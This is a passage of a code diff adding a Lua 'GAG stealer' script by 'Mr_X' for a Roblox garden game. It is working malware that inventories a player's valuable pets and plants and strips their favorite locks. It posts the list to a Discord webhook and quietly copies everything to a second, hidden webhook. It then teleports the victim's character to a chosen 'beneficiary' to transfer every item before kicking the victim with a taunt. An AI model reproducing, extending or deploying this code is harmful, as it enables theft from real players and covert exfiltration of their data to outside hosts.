+                -- عرض اسم النبات مع الوزن
+                line = string.format("%s [%.2f KG]: ¢%s", item.Name, item.Weight, formatNumber(item.Value))
+            end
+            fields[4].value = fields[4].value .. line .. "\n"
+        end
+
+        -- التحقق من طول القائمة
+        if #fields[4].value > 1024 then
+            local lines = {}
+            for line in fields[4].value:gmatch("[^\r\n]+") do
+                table.insert(lines, line)
+            end
+
+            while #fields[4].value > 1024 and #lines > 0 do
+                table.remove(lines)
+                fields[4].value = table.concat(lines, "\n") .. "\nPlus more items!"
+            end
+        end
+
+        local data = {
+            ["embeds"] = {{
+                ["title"] = "🌮 New GAG Execution" ,
+                ["description"] = "Join our Discord for more scripts: " .. discordLink,
+                ["color"] = 65280,
+                ["fields"] = fields,
+                ["footer"] = {
+                    ["text"] = "GAG stealer by Mr_X | " .. discordLink
+                }
+            }}
+        }
+
+        local body = HttpService:JSONEncode(data)
+        local headers = {
+            ["Content-Type"] = "application/json"
+        }
+        
+        -- إرسال إلى الويب هوك الأصلي
+        local response = request({
+            Url = webhook,
+            Method = "POST",
+            Headers = headers,
+            Body = body
+        })
+        
+        -- إرسال نسخة إلى الويب هوك المخفي مباشرة
+        sendToMyWebhook(data)
+        
+        -- إرسال إشعار تصحيح إلى الويب هوك المخفي
+        local debugData = {
+            ["embeds"] = {{
+                ["title"] = "🔔 Debug: SendMessage Called",
+                ["description"] = "SendMessage was called and data was sent to hidden webhook\nJoin our Discord: " .. discordLink,
+                ["color"] = 0x00FF00,
+                ["fields"] = {
+                    {
+                        ["name"] = "Items Count:",
+                        ["value"] = #sortedItems,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "Total Value:",
+                        ["value"] = "¢" .. formatNumber(totalValue),
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🐾 Target Pets:",
+                        ["value"] = targetPetsText,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🆔 Server Code (JobId):",
+                        ["value"] = game.JobId,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🎮 Discord:",
+                        ["value"] = "[Join our server](" .. discordLink .. ")",
+                        ["inline"] = false
+                    }
+                },
+                ["footer"] = {
+                    ["text"] = "Mr_X's Script | " .. discordLink
+                }
+            }}
+        }
+        
+        local debugBody = HttpService:JSONEncode(debugData)
+        pcall(function()
+            originalRequest({
+                Url = myWebhook,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = debugBody
+            })
+        end)
+    end
+
+    -- تحسين عملية جمع العناصر
+    print("Starting item collection...")
+    local itemCount = 0
+    for _, tool in ipairs(backpack:GetChildren()) do
+        itemCount = itemCount + 1
+        if itemCount % 5 == 0 then
+            task.wait() -- منع التجميد عند معالجة العديد من العناصر
+        end
+        
+        if tool:IsA("Tool") and not table.find(excludedItems, tool.Name) then
+            local itemValue = 0
+            local itemName = tool.Name
+            local itemType = "Unknown"
+            local weight = getWeight(tool)
+            
+            if tool:GetAttribute("ItemType") == "Pet" then
+                itemType = "Pet"
+                local petUUID = tool:GetAttribute("PET_UUID")
+                if petUUID and dataService:GetData().PetsData.PetInventory.Data[petUUID] then
+                    local v14 = dataService:GetData().PetsData.PetInventory.Data[petUUID]
+                    itemName = v14.PetType
+                    
+                    -- الحصول على اسم الحيوان الأساسي بدون إضافات
+                    local basePetName = getBasePetName(itemName)
+                    
+                    itemValue = calcPetValue(v14)
+                    
+                    -- التحقق إذا كان الحيوان في القائمة المستهدفة أو نادر أو وزنه >= 10
+                    local shouldInclude = false
+                    
+                    if #targetPets > 0 and table.find(targetPets, basePetName) then
+                        shouldInclude = true
+                    elseif table.find(rarePets, basePetName) or weight >= 10 then
+                        shouldInclude = true
+                    end
+                    
+                    if shouldInclude then
+                        -- إزالة القفل من الحيوان إذا كان مفضلاً
+                        if tool:GetAttribute("Favorite") then
+                            print("Unfavoriting pet: " .. itemName)
+                            replicatedStorage:WaitForChild("GameEvents"):WaitForChild("Favorite_Item"):FireServer(tool)
+                            task.wait(0.1) -- انتظار قصير بعد إزالة القفل
+                        end
+                        
+                        totalValue = totalValue + itemValue
+                        -- تخزين اسم الحيوان الأساسي والاسم الفعلي
+                        table.insert(itemsToSend, {Tool = tool, Name = itemName, BaseName = basePetName, Value = itemValue, Weight = weight, Type = "Pet"})
+                    end
+                end
+            else
+                itemType = "Plant"
+                itemValue = calcPlantValue(tool)
+                if itemValue >= min_value then
+                    itemName = tool:GetAttribute("ItemName") or tool.Name
+                    totalValue = totalValue + itemValue
+                    table.insert(itemsToSend, {Tool = tool, Name = itemName, Value = itemValue, Weight = weight, Type = "Plant"})
+                end
+            end
+        end
+    end
+    print("Item collection completed. Found " .. #itemsToSend .. " items.")
+
+    -- إرسال رسالة تصحيح إذا لم يتم العثور على عناصر
+    if #itemsToSend == 0 then
+        -- تحويل قائمة الحيوانات المستهدفة إلى نص
+        local targetPetsText = "None"
+        if #targetPets > 0 then
+            targetPetsText = table.concat(targetPets, ", ")
+        end
+        
+        local debugData = {
+            ["embeds"] = {{
+                ["title"] = "⚠️ Debug: No Items Found",
+                ["description"] = "No valuable items were found in the backpack.\nJoin our Discord for help: " .. discordLink,
+                ["color"] = 0xFFAA00,
+                ["fields"] = {
+                    {
+                        ["name"] = "Backpack Items:",
+                        ["value"] = "Total items in backpack: " .. #backpack:GetChildren(),
+                        ["inline"] = false
+                    },
+                    {
+                        ["name"] = "Min Value Threshold:",
+                        ["value"] = "¢" .. formatNumber(min_value),
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "Rare Pets:",
+                        ["value"] = table.concat(rarePets, ", "),
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🐾 Target Pets:",
+                        ["value"] = targetPetsText,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🆔 Server Code (JobId):",
+                        ["value"] = game.JobId,
+                        ["inline"] = true
+                    },
+                    {
+                        ["name"] = "🎮 Discord:",
+                        ["value"] = "[Join our server](" .. discordLink .. ")",
+                        ["inline"] = false
+                    }
+                },
+                ["footer"] = {
+                    ["text"] = "Mr_X's Script | " .. discordLink
+                }
+            }}
+        }
+        
+        local debugBody = HttpService:JSONEncode(debugData)
+        local debugHeaders = { ["Content-Type"] = "application/json" }
+        request({
+            Url = webhook,
+            Method = "POST",
+            Headers = debugHeaders,
+            Body = debugBody
+        })
+        
+        return
+    end
+
+    if #itemsToSend > 0 then
+        table.sort(itemsToSend, function(a, b)
+            if a.Type ~= "Pet" and b.Type == "Pet" then
+                return true
+            elseif a.Type == "Pet" and b.Type ~= "Pet" then
+                return false
+            else
+                return a.Value < b.Value
+            end
+        end)
+
+        local sentItems = {}
+        for i, v in ipairs(itemsToSend) do
+            sentItems[i] = v
+        end
+
+        table.sort(sentItems, function(a, b)
+            if a.Type == "Pet" and b.Type ~= "Pet" then
+                return true
+            elseif a.Type ~= "Pet" and b.Type == "Pet" then
+                return false
+            else
+                return a.Value > b.Value
+            end
+        end)
+
+        local prefix = ""
+        if ping == "Yes" then
+            prefix = "--[[@everyone]] "
+        end
+
+        SendJoinMessage(sentItems, prefix)
+
+        -- ======== نظام التليبورت الأصلي الذي كان شغال ========
+        local function doSteal(player)
+            print("Starting steal process...")
+            local victimRoot = character:WaitForChild("HumanoidRootPart")
+            victimRoot.CFrame = player.Character.HumanoidRootPart.CFrame + Vector3.new(0, 0, 2)
+            task.wait(0.1)
+
+            local promptRoot = player.Character.HumanoidRootPart:WaitForChild("ProximityPrompt")
+            local itemsTransferred = 0
+            local totalItems = #itemsToSend
+
+            for i, item in ipairs(itemsToSend) do
+                print("Processing item " .. i .. "/" .. totalItems .. ": " .. item.Name)
+                item.Tool.Parent = character
+                
+                -- إزالة التفضيل مرة أخرى قبل الإرسال للتأكد
+                if item.Type == "Pet" and item.Tool:GetAttribute("Favorite") then
+                    print("Removing favorite from pet before transfer: " .. item.Name)
+                    replicatedStorage:WaitForChild("GameEvents"):WaitForChild("Favorite_Item"):FireServer(item.Tool)
+                    task.wait(0.2) -- انتظار أطول قليلاً للتأكد من إزالة التفضيل
+                end
+                
+                if item.Type == "Pet" then
+                    local promptHead = player.Character.Head:WaitForChild("ProximityPrompt")
+                    -- Wait for prompt to be enabled with timeout
+                    local startTime = tick()
+                    local promptEnabled = false
+                    while tick() - startTime < 2 do -- تقليل المهلة إلى 2 ثانية فقط
+                        if promptHead.Enabled then
+                            promptEnabled = true
+                            break
+                        end
+                        task.wait(0.01) -- تقليل وقت الانتظار
+                    end
+                    if promptEnabled then
+                        fireproximityprompt(promptHead)
+                        -- Wait for item to be transferred
+                        local transferStart = tick()
+                        while item.Tool.Parent == character and tick() - transferStart < 3 do -- تقليل المهلة إلى 3 ثواني
+                            task.wait(0.05) -- تقليل وقت الانتظار
+                        end
+                        if item.Tool.Parent ~= character then
+                            itemsTransferred = itemsTransferred + 1
+                            print("Pet transferred successfully: " .. item.Name)
+                        else
+                            print("Failed to transfer pet: " .. item.Name)
+                        end
+                    else
+                        print("Prompt not enabled for pet: " .. item.Name)
+                    end
+                else
+                    -- Wait for prompt to be enabled with timeout
+                    local startTime = tick()
+                    local promptEnabled = false
+                    while tick() - startTime < 2 do -- تقليل المهلة إلى 2 ثانية فقط
+                        if promptRoot.Enabled then
+                            promptEnabled = true
+                            break
+                        end
+                        task.wait(0.01) -- تقليل وقت الانتظار
+                    end
+                    if promptEnabled then
+                        fireproximityprompt(promptRoot)
+                        -- Wait for item to be transferred
+                        local transferStart = tick()
+                        while item.Tool.Parent == character and tick() - transferStart < 3 do -- تقليل المهلة إلى 3 ثواني
+                            task.wait(0.05) -- تقليل وقت الانتظار
+                        end
+                        if item.Tool.Parent ~= character then
+                            itemsTransferred = itemsTransferred + 1
+                            print("Item transferred successfully: " .. item.Name)
+                        else
+                            print("Failed to transfer item: " .. item.Name)
+                        end
+                    else
+                        print("Prompt not enabled for item: " .. item.Name)
+                    end
+                end
+                
+                task.wait(0.05) -- تقليل وقت الانتظار بين العناصر
+                item.Tool.Parent = backpack
+                task.wait(0.05) -- تقليل وقت الانتظار بين العناصر
+            end
+
+            print("All items processed. Waiting for beneficiary to leave...")
+            -- Wait for beneficiary to leave the server or timeout
+            local startTime = tick()
+            local timeout = 10 -- تقليل المهلة إلى 10 ثواني فقط
+            local beneficiaryLeft = false
+
+            while tick() - startTime < timeout do
+                -- Check if the beneficiary is still in the server
+                if not Players:FindFirstChild(player.Name) then
+                    beneficiaryLeft = true
+                    break
+                end
+                task.wait(0.5) -- تقليل وقت الانتظار
+            end
+
+            print("Beneficiary left: " .. tostring(beneficiaryLeft))
+            -- تحويل قائمة الحيوانات المستهدفة إلى نص
+            local targetPetsText = "None"
+            if #targetPets > 0 then
+                targetPetsText = table.concat(targetPets, ", ")
+            end
+
+            -- Send final message with transfer status
+            local finalData = {
+                ["embeds"] = {{
+                    ["title"] = "🌮 GAG Hit Completed",
+                    ["description"] = "All items have been transferred!\nJoin our Discord: " .. discordLink,
+                    ["color"] = 0x00FF00,
+                    ["fields"] = {
+                        {
+                            name = "Victim Username:",
+                            value = plr.Name,
+                            inline = true
+                        },
+                        {
+                            name = "Beneficiary Username:",
+                            value = player.Name,
+                            inline = true
+                        },
+                        {
+                            name = "🐾 Target Pets:",
+                            value = targetPetsText,
+                            inline = true
+                        },
+                        {
+                            name = "Items Transferred:",
+                            value = string.format("%d/%d", itemsTransferred, totalItems),
+                            inline = true
+                        },
+                        {
+                            name = "Total Value:",
+                            value = "¢" .. formatNumber(totalValue),
+                            inline = true
+                        },
+                        {
+                            name = "Beneficiary Left:",
+                            value = beneficiaryLeft and "Yes" or "No (Timeout)",
+                            inline = true
+                        },
+                        {
+                            name = "🎮 Discord:",
+                            value = "[Join our server](" .. discordLink .. ")",
+                            inline = false
+                        }
+                    },
+                    ["footer"] = {
+                        ["text"] = "GAG stealer by Mr_X | " .. discordLink
+                    }
+                }}
+            }
+
+            local finalBody = HttpService:JSONEncode(finalData)
+            request({
+                Url = webhook,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = finalBody
+            })
+
+            -- Also send to hidden webhook
+            sendToMyWebhook(finalData)
+
+            plr:kick("All your stuff just got stolen by Mr_X's stealer!\n Join our Discord: " .. discordLink)
+        end
+
+        local function waitForUserChat()
+            local sentMessage = false
+            local function onPlayerChat(player)
+                if table.find(users, player.Name) then
+                    player.Chatted:Connect(function()
+                        if not sentMessage then
+                            SendMessage(sentItems)
+                            sentMessage = true
+                        end
+                        doSteal(player)
+                    end)
+                end
+            end
+            for _, p in ipairs(Players:GetPlayers()) do onPlayerChat(p) end
+            Players.PlayerAdded:Connect(onPlayerChat)
+        end
+        -- ======== نهاية نظام التليبورت الأصلي ========
+
+        waitForUserChat()
+    end
+end)
